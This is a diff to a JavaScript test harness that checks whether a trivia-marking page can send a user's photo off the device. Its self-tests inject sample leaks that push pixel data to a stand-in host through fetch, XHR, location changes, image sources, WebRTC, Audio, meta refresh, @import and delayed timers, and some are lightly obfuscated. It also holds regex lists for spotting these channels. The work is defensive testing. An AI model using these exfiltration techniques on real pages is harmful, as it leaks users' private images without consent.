@@ -56,7 +56,8 @@ var DOORS = [['import()', /\bimport\s*\(/], ['location.href, assign or replace',
   ['a src, href or action set by setAttribute', /setAttribute\s*\(\s*["'](src|href|action|formaction|srcset|poster|ping)["']/i], ['a form submit', /\.(request)?[sS]ubmit\s*\(/],
   ['a Worker', /\bnew\s+(Shared)?Worker\s*\(|importScripts/], ['the clipboard', /clipboard/], ['srcdoc or srcset', /srcdoc|srcset/], ['a .href set', /\.href\s*=[^=]/], ['document.write', /document\s*\.\s*write/],
   ['WebRTC or WebTransport', /RTCPeerConnection|RTCDataChannel|createDataChannel|WebTransport/], ['new Audio(url)', /\bnew\s+Audio\s*\(/], ['outerHTML', /outerHTML/],
-  ['a bare location assignment', /\blocation\s*=[^=]/]];
+  ['a bare location assignment', /\blocation\s*=[^=]/],
+  ['a location part set', /\blocation\s*\.\s*(search|pathname|hash|host|hostname|port|protocol)\s*=[^=]/]];
 PHONE_PICTURE_FILES.forEach(function (f) {
   var src = readFile(f), hits = DOORS.filter(function (b) { return b[1].test(src); }).map(function (b) { return b[0]; });
   show(f + ': no other door out (' + DOORS.map(function (b) { return b[0]; }).join(', ') + ')', hits.length === 0, hits.join(', '));
@@ -103,7 +104,7 @@ var FP = (function () {
   return { at: at, keys: keys };
 })();
 /* where the photo is in a list of texts: its own bytes or base64 (also URL-escaped), a data: URL, a long base64 run, a long run
-   of numbers, a typed array written out as an object, or anything over 2000 characters */
+   of numbers, a typed array written out as an object, or anything over 2000 characters (except a whole HTML write: the marking list is legitimately long, and all its other rules still apply) */
 function photoIn(list) {
   var why = [];
   list.forEach(function (t) {
@@ -115,7 +116,7 @@ function photoIn(list) {
       if (/(\d{1,3}\s*,\s*){64,}/.test(s)) why.push('a run of pixel numbers in ' + t.slice(0, 50));
       if (/("\d+"\s*:\s*\d{1,3}\s*,\s*){32,}/.test(s)) why.push('a typed array written out in ' + t.slice(0, 50));
     });
-    if (t.length > 2000) why.push(t.length + ' characters in ' + t.slice(0, 50));
+    if (t.length > 2000 && t.indexOf('html: ') !== 0) why.push(t.length + ' characters in ' + t.slice(0, 50));
   });
   return why;
 }
@@ -148,12 +149,36 @@ function ImageData(data, w, h) { this.data = data; this.width = w; this.height =
 function URLSearchParams(s) { var m = {}; String(s || '').replace(/^\?/, '').split('&').forEach(function (p) { if (!p) return; var i = p.indexOf('='); m[decodeURIComponent(i < 0 ? p : p.slice(0, i))] = i < 0 ? '' : decodeURIComponent(p.slice(i + 1)); }); this.get = function (k) { return k in m ? m[k] : null; }; }
 var URL = { createObjectURL: function (f) { var u = 'blob:https://venueplay.com.au/' + URLS.made.length; URLS.made.push({ url: u, file: f }); return u; },
   revokeObjectURL: function (u) { URLS.freed.push(u); } };
-function setTimeout(f) { TIMERS.push(f); return TIMERS.length; }
-function clearTimeout() {}
-function requestAnimationFrame() { return 0; }
-function cancelAnimationFrame() {}
-var LOC = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html',
+/* timers, intervals and animation frames really run (added 18 Nov, review 3 of the tests): each is queued against a virtual clock and
+   runTimers() runs the due ones in order, a bounded window at a time, so a leak the page schedules for later is seen like any other */
+var CLOCK = 0, TSEQ = 0, TFIRED = 0;
+function timerAdd(f, ms, every, args) { if (typeof f !== 'function') return 0; TIMERS.push({ id: ++TSEQ, f: f, at: CLOCK + Math.max(0, +ms || 0), every: every ? Math.max(1, +ms || 0) : 0, args: args }); return TSEQ; }
+function timerDel(id) { TIMERS = TIMERS.filter(function (t) { return t.id !== id; }); }
+function setTimeout(f, ms) { return timerAdd(f, ms, false, Array.prototype.slice.call(arguments, 2)); }
+function setInterval(f, ms) { return timerAdd(f, ms, true, Array.prototype.slice.call(arguments, 2)); }
+function clearTimeout(id) { timerDel(id); }
+function clearInterval(id) { timerDel(id); }
+function requestAnimationFrame(f) { return timerAdd(function () { f(CLOCK); }, 16, false, []); }
+function cancelAnimationFrame(id) { timerDel(id); }
+function runTimers(windowMs, maxFires) {
+  var end = CLOCK + windowMs, fired = 0;
+  for (;;) {
+    var due = TIMERS.filter(function (t) { return t.at <= end; }).sort(function (a, b) { return a.at - b.at || a.id - b.id; })[0];
+    if (!due || fired >= maxFires) break;
+    CLOCK = Math.max(CLOCK, due.at); fired++; TFIRED++;
+    if (due.every) due.at = CLOCK + due.every; else timerDel(due.id);
+    try { due.f.apply(null, due.args); } catch (e) {}
+    return true;   // one at a time: the caller lets the promises settle between timers
+  }
+  CLOCK = Math.max(CLOCK, end); return false;
+}
+var LOCV = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html', hash: '', host: 'venueplay.com.au', hostname: 'venueplay.com.au' };
+var LOC = {
   assign: function (u) { out('a page move', u); }, replace: function (u) { out('a page move', u); }, reload: function () {} };
+/* every part of location is an accessor: reading gives the value, setting any of them is a page move (added 18 Nov, review 3 of the tests) */
+['search', 'pathname', 'hash', 'host', 'hostname'].forEach(function (k) {
+  Object.defineProperty(LOC, k, { enumerable: true, get: function () { return LOCV[k]; }, set: function (u) { out('a page move', u); } });
+});
 /* location is an accessor on the global (not a var), so window.location = url and a bare location = url are recorded as a page move */
 Object.defineProperty(window, 'location', { configurable: true, get: function () { return LOC; }, set: function (u) { out('a page move', u); } });
 Object.defineProperty(LOC, 'href', { get: function () { return 'https://venueplay.com.au' + this.pathname + this.search; }, set: function (u) { out('a page move', u); } });
@@ -195,15 +220,19 @@ El.prototype.getContext = function () { return this.__ctx || (this.__ctx = new C
 El.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png;base64,AAAA'; };
 El.prototype.toBlob = function (cb) { note('toBlob'); if (cb) Promise.resolve().then(function () { cb({}); }); };
 El.prototype.submit = El.prototype.requestSubmit = function () { out('a form submit', this.attrs); };
-El.prototype.insertAdjacentHTML = function (w, h) { if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(h)) out('HTML with a src', h); };
+/* every HTML string the page writes goes into VALS whole (so the photo finder searches all of it, not only src/href), and any attribute or
+   rule that can fetch an address is a door in itself: meta refresh, @import, background=, formaction, xlink:href, content with url= */
+var HTMLDOOR = /\b(src|href|srcset|action|formaction|poster|data|ping|background|http-equiv|xlink:href)\s*=|\burl\s*=|url\s*\(|@import/i;
+function htmlWrite(v) { v = String(v); if (v !== '') VALS.push('html: ' + v); if (HTMLDOOR.test(v)) out('HTML with a src', v); }
+El.prototype.insertAdjacentHTML = function (w, h) { htmlWrite(h); };
 Object.defineProperty(El.prototype, 'outerHTML', { get: function () { return this.__ohtml || ''; }, set: function (v) {
-  this.__ohtml = String(v); if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(this.__ohtml)) out('HTML with a src', v); } });
+  this.__ohtml = String(v); htmlWrite(v); } });
 ['src', 'href', 'action', 'srcdoc', 'srcset', 'poster', 'data', 'ping', 'formAction'].forEach(function (k) {
   Object.defineProperty(El.prototype, k, { get: function () { return (this.__u && this.__u[k]) || ''; }, set: function (v) {
     (this.__u = this.__u || {})[k] = v; if (!made(v)) out(this.tagName.toLowerCase() + '.' + k, v); } });
 });
 Object.defineProperty(El.prototype, 'innerHTML', { get: function () { return this.__html || ''; }, set: function (v) {
-  this.__html = String(v); if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(this.__html)) out('HTML with a src', v); } });
+  this.__html = String(v); htmlWrite(v); } });
 Object.defineProperty(El.prototype, 'style', { get: function () {
   if (!this.__style) this.__style = new Proxy({}, { set: function (o, k, v) { o[k] = v; if (/url\s*\(/i.test(String(v))) out('a style url()', v); return true; } });
   return this.__style; }, set: function () {} });
@@ -259,7 +288,14 @@ var inline = markSrc.match(/<script>([\s\S]*?)<\/script>/g);
 var pageJs = inline[inline.length - 1].replace(/^<script>/, '').replace(/<\/script>$/, '');
 
 function settle() { return new Promise(function (res) { var n = 0; (function spin() { if (++n > 40) return res(); Promise.resolve().then(spin); })(); }); }
-async function settled() { for (var i = 0; i < 6; i++) await settle(); }
+async function settled() {
+  for (var i = 0; i < 6; i++) await settle();
+  // then let the clock run: up to 10 virtual seconds and 40 timers, the promises settling after each one
+  var end = CLOCK + 10000, n = 0;
+  while (n++ < 40 && runTimers(end - CLOCK, 1)) await settle();
+  CLOCK = Math.max(CLOCK, end);
+  for (var j = 0; j < 3; j++) await settle();
+}
 
 (async function () {
   (0, eval)(pageJs);
@@ -353,19 +389,50 @@ async function settled() { for (var i = 0; i < 6; i++) await settle(); }
   OTHER.pop();
   var o1 = OUT.length;
   (0, eval)('var pc = new RTCPeerConnection({}); pc.createDataChannel("x").send("1"); new Audio("https://x.test/a.mp3?d=1"); var au = new Audio(); au.src = "https://x.test/b.mp3";' +
-    'document.getElementById("waitList").outerHTML = "<img src=\'https://x.test/p.gif\'>"; window.location = "https://x.test/"; location = "https://x.test/"; document.location = "https://x.test/";');
+    'document.getElementById("waitList").outerHTML = "<img src=\'https://x.test/p.gif\'>"; window.location = "https://x.test/"; location = "https://x.test/"; document.location = "https://x.test/";' +
+    'new WebTransport("https://x.test/"); location.search = "?d=1"; location.pathname = "/p"; location.hash = "#d"; location.host = "x.test"; location.hostname = "x.test";' +
+    'var hb = document.getElementById("waitList"); hb.innerHTML = \'<meta http-equiv="refresh" content="0;URL=https://x.test/p">\'; hb.innerHTML = \'<style>@import "https://x.test/p.css";</style>\';' +
+    'hb.innerHTML = \'<table background="https://x.test/p.gif"></table>\'; hb.insertAdjacentHTML("beforeend", \'<video poster="https://x.test/p.gif"></video>\'); hb.insertAdjacentHTML("beforeend", \'<object data="https://x.test/p"></object>\');' +
+    'hb.insertAdjacentHTML("beforeend", \'<form action="https://x.test/p"></form>\'); hb.insertAdjacentHTML("beforeend", \'<button formaction="https://x.test/p"></button>\'); hb.insertAdjacentHTML("beforeend", \'<img srcset="https://x.test/p 2x">\');' +
+    'hb.insertAdjacentHTML("beforeend", \'<a ping="https://x.test/p">a</a>\'); hb.insertAdjacentHTML("beforeend", \'<svg><use xlink:href="https://x.test/p#a"></use></svg>\'); hb.insertAdjacentHTML("beforeend", \'<meta content="0;url=https://x.test/p">\');');
   var seen2 = OUT.slice(o1).join('|');
-  show('the recorders catch a WebRTC data channel (made and sent on), new Audio(url), an Audio src set later, an <img> set by outerHTML, and a bare window.location, location and document.location assignment',
-    seen2 === 'RTCPeerConnection|RTCPeerConnection.createDataChannel|RTCDataChannel.send|new Audio|Audio.src|HTML with a src|a page move|a page move|a page move', seen2);
-  var sample = 'x = new RTCPeerConnection(); c = pc.createDataChannel("a"); new WebTransport(u); new Audio(u); el.outerHTML = h; window.location = u; location = u; document.location = u;';
+  show('the recorders catch a WebRTC data channel (made and sent on), new Audio(url), an Audio src set later, an <img> set by outerHTML, and a bare window.location, location and document.location assignment, WebTransport, a set of location.search, pathname, hash, host and hostname, and HTML (innerHTML, insertAdjacentHTML) with a meta refresh, @import, background, poster, data, action, formaction, srcset, ping, xlink:href or content url=',
+    seen2 === 'RTCPeerConnection|RTCPeerConnection.createDataChannel|RTCDataChannel.send|new Audio|Audio.src|HTML with a src|a page move|a page move|a page move|WebTransport|a page move|a page move|a page move|a page move|a page move|' +
+      'HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src|HTML with a src', seen2);
+  var sample = 'x = new RTCPeerConnection(); c = pc.createDataChannel("a"); new Audio(u); el.outerHTML = h; window.location = u; location = u; document.location = u; location.search = u;';
+  var sample2 = 'new WebTransport(u);', hitNames2 = DOORS.filter(function (d) { return d[1].test(sample2); }).map(function (d) { return d[0]; });
   var hitNames = DOORS.filter(function (d) { return d[1].test(sample); }).map(function (d) { return d[0]; });
-  show('the file look sees what it looks for: WebRTC, WebTransport, new Audio(, outerHTML and a bare location assignment are all on its list, and a == compare is not',
-    ['WebRTC or WebTransport', 'new Audio(url)', 'outerHTML', 'a bare location assignment'].every(function (n) { return hitNames.indexOf(n) >= 0; }) && !/\blocation\s*=[^=]/.test('if (location == u) {}'), hitNames.join(','));
+  show('the file look sees what it looks for: WebRTC, new Audio(, outerHTML, a bare location assignment and a location.search or pathname set are all on its list, WebTransport alone is on it too, and a == compare or a read of location.search is not',
+    ['WebRTC or WebTransport', 'new Audio(url)', 'outerHTML', 'a bare location assignment', 'a location part set'].every(function (n) { return hitNames.indexOf(n) >= 0; }) && hitNames2.join() === 'WebRTC or WebTransport' &&
+      !/\blocation\s*=[^=]/.test('if (location == u) {}') && DOORS.every(function (d) { return !d[1].test('if (location.search == u) { x = location.pathname; }'); }), hitNames.join(',') + ' / ' + hitNames2.join(','));
+  // timers really run: six leaks the page only makes LATER (setTimeout, setInterval, requestAnimationFrame, a promise chain) are seen like any other
+  var oD = OUT.length, nD = NET.length, otD = OTHER.length, vD = VALS.length, fD = TFIRED;
+  (0, eval)('var dpx = Array.prototype.slice.call(PHOTO.data, 0, 400).join(",");' +
+    'setTimeout(function () { fetch("https://x.test/p", { method: "POST", keepalive: true, body: dpx }); }, 500);' +
+    'setTimeout(function () { var x = new XMLHttpRequest(); x.open("POST", "https://x.test/p"); x.send(dpx); }, 1500);' +
+    'var dn = 0, di = setInterval(function () { if (++dn === 2) { clearInterval(di); window["loc" + "ation"] = "https://x.test/p?d=" + dpx; } }, 700);' +
+    'requestAnimationFrame(function () { var im = document.createElement("im" + "g"); im.setAttribute("s" + "rc", "https://x.test/p.gif?d=" + dpx); });' +
+    'requestAnimationFrame(function () { setTimeout(function () { var pc = new window["RTCPeer" + "Connection"](); pc.createDataChannel("d").send(dpx); }, 2000); });' +
+    'Promise.resolve().then(function () { setTimeout(function () { Promise.resolve().then(function () { new Audio("https://x.test/a.mp3?d=" + dpx); }); }, 3000); });');
+  await settled();
+  var dOut = OUT.slice(oD).join('|');
+  show('timers really run: six leaks made later (a fetch and an XHR in setTimeout, a location move in setInterval, an img by requestAnimationFrame, a WebRTC data channel and an Audio after a timer and a promise) are all seen, with the photo in the values',
+    NET.length === nD + 1 && OTHER.length === otD + 2 && /^img src\|a page move\|RTCPeerConnection\|RTCPeerConnection.createDataChannel\|RTCDataChannel.send\|new Audio$/.test(dOut) && TFIRED - fD >= 8 && photoIn(VALS.slice(vD)).length >= 4,
+    'net ' + (NET.length - nD) + ', other ' + (OTHER.length - otD) + ', ' + dOut + ', fired ' + (TFIRED - fD));
+  OTHER.length = otD;
+
   var slice = Array.prototype.slice.call(PHOTO.data, FP.at, FP.at + 300);
   var tries = [slice.join(','), JSON.stringify(PHOTO.data).slice(0, 4000), 'data:image/png;base64,' + b64(slice.slice(1)), 'https://x.test/p?d=' + encodeURIComponent(b64(slice.slice(2))),
     'x' + b64(slice) + 'y', 'https://x.test/p.gif?d=' + slice.slice(0, 24).join(','), 'https://x.test/p.gif?d=' + b64(slice.slice(0, 30))];   // the last two are too short for the general rules: only the photo's own bytes find them
   var found = tries.map(function (t) { return photoIn([t]).length > 0; });
-  show('the photo finder finds the drawn photo as a list of bytes, as a JSON object, in a data: URL, as escaped base64 in an address, as bare base64, and as a short list or short base64 in an address that only its own bytes give away', found.every(Boolean), found.join(','));
+  var px = slice.slice(0, 400).join(','), v0 = VALS.length, ha = document.getElementById('waitList');
+  ['<meta http-equiv="refresh" content="0;URL=https://x.test/p?d=' + px + '">', '<style>@import "https://x.test/p.css?d=' + px + '";</style>', '<table background="https://x.test/p.gif?d=' + px + '"></table>', '<p>' + px + '</p>'].forEach(function (h) {
+    var n = VALS.length; ha.innerHTML = h; found.push(photoIn(VALS.slice(n)).length > 0);
+    n = VALS.length; ha.outerHTML = h; found.push(photoIn(VALS.slice(n)).length > 0);
+    n = VALS.length; ha.insertAdjacentHTML('beforeend', h); found.push(photoIn(VALS.slice(n)).length > 0);
+  });
+  location.search = '?d=' + px; location.pathname = '/p/' + px; found.push(photoIn(VALS.slice(v0)).length > 0 && OUT.slice(-2).join() === 'a page move,a page move');
+  show('the photo finder finds the drawn photo as a list of bytes, as a JSON object, in a data: URL, as escaped base64 in an address, as bare base64, and as a short list or short base64 in an address that only its own bytes give away, and in HTML written by innerHTML, outerHTML or insertAdjacentHTML (meta refresh, @import, background=, plain text) and in a location.search or pathname set', found.every(Boolean), found.join(','));
 
   if (bad) { print('\n' + bad + ' FAILED of ' + ran); throw new Error('paper photo no upload: ' + bad + ' failed'); }
   FINISHED = true;
